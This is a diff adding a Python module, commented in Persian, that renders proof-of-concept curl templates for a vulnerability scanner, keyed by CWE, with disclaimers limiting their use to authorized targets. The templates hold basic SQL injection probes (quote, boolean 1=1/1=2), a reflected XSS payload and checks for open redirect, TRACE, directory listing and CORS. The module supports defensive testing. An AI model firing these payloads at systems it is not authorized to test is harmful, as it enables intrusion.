@@ -1,0 +1,133 @@
+"""
+قالب‌های PoC — جایگزین بدون هزینه برای «نوشتن PoC با مدل زبانی» در OpenHack.
+
+قانون مهم OpenHack که اینجا هم رعایت می‌شود:
+    اسکن سورس، PoC را فقط *می‌نویسد* و هرگز اجرا نمی‌کند.
+
+هر قالب چند placeholder دارد:
+    {target}   آدرس پایه هدف (مثلاً http://localhost:18080)
+    {param}    نام پارامتر آسیب‌پذیر
+    {payload}  مقدار تستی
+"""
+
+from __future__ import annotations
+
+POC_DISCLAIMER = (
+    "این PoC فقط برای بازتولید دستی روی نمونه‌ای است که مالک آن هستید "
+    "یا مجوز کتبی تست آن را دارید. ShadowScanner آن را اجرا نکرده است."
+)
+
+POC_LANGUAGES = ("bash", "python", "http")
+
+DEFAULT_POC = """# PoC — {title}
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# ۱) درخواست را دستی بازتولید کنید:
+curl -i "{target}" | head -n 40
+
+# ۲) شواهد گزارش‌شده را با پاسخ سرور مقایسه کنید.
+"""
+
+_POC_TEMPLATES: dict[str, str] = {
+    "CWE-89": """# PoC — SQL Injection
+# هدف: {target}   پارامتر: {param}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# ۱) نسخه پایه (رفتار عادی)
+curl -s "{target}" | head -c 400
+
+# ۲) تزریق کوتیشن برای دیدن خطای SQL
+curl -s --get --data-urlencode "{param}='" "{target}" | head -c 600
+
+# ۳) بررسی Boolean-based (دو پاسخ باید متفاوت باشند)
+curl -s --get --data-urlencode "{param}=1 AND 1=1" "{target}" | wc -c
+curl -s --get --data-urlencode "{param}=1 AND 1=2" "{target}" | wc -c
+""",
+    "CWE-79": """# PoC — Cross-Site Scripting (Reflected)
+# هدف: {target}   پارامتر: {param}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# ۱) نشانگر بی‌خطر برای بررسی بازتاب
+curl -s --get --data-urlencode "{param}=shsxq9z" "{target}" | grep -o "shsxq9z" | head
+
+# ۲) اگر نشانگر خام در پاسخ HTML برگشت، تگ اسکریپت را تست کنید
+curl -s --get --data-urlencode '{param}=shsxq9z<script>alert(1)</script>' "{target}" | grep -o "<script>alert(1)</script>"
+""",
+    "CWE-601": """# PoC — Open Redirect
+# هدف: {target}   پارامتر: {param}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# ۱) بدون دنبال‌کردن Redirect، هدر Location را ببینید:
+curl -s -o /dev/null -D - --get --data-urlencode "{param}={payload}" "{target}" | grep -i "^location"
+
+# ۲) اگر Location به دامنه بیرونی اشاره کرد، یافته تأیید است.
+""",
+    "CWE-538": """# PoC — افشای فایل حساس
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+curl -s -i "{target}" | head -n 30
+# اگر محتوای فایل برگشت، دسترسی این مسیر را در وب‌سرور ببندید.
+""",
+    "CWE-693": """# PoC — متد HTTP غیرضروری / هدرهای امنیتی
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# متدهای مجاز:
+curl -s -i -X OPTIONS "{target}" | grep -i "^allow"
+
+# فعال بودن TRACE (اثبات XST):
+curl -s -i -X TRACE "{target}" | head -n 20
+""",
+    "CWE-548": """# PoC — Directory Listing
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+curl -s "{target}" | grep -i "Index of /"
+""",
+    "CWE-200": """# PoC — افشای اطلاعات
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+curl -s -i "{target}" | head -n 40
+""",
+    "CWE-942": """# PoC — CORS بیش از حد باز
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+curl -s -i -H "Origin: https://example.invalid" "{target}" | grep -i "access-control-allow"
+""",
+}
+
+
+def render_poc(
+    cwe_id: str,
+    target: str,
+    param: str = "",
+    payload: str = "",
+    title: str = "",
+) -> str:
+    """
+    متن PoC را برای یک CWE برمی‌گرداند. اگر قالبی نبود، قالب پیش‌فرض
+    برگردانده می‌شود تا هر یافته حداقل یک اسکریپت بازتولید داشته باشد.
+    """
+    template = _POC_TEMPLATES.get(cwe_id) or DEFAULT_POC
+
+    values = {
+        "target": target or "http://TARGET",
+        "param": param or "PARAM",
+        "payload": payload or "https://example.invalid/poc",
+        "title": title or cwe_id or "finding",
+    }
+
+    body = template
+    for key, value in values.items():
+        body = body.replace("{" + key + "}", str(value))
+
+    return f"{body}\n# {POC_DISCLAIMER}\n"
+
+
+def has_template(cwe_id: str) -> bool:
+    """آیا برای این CWE قالب اختصاصی داریم؟"""
+    return cwe_id in _POC_TEMPLATES
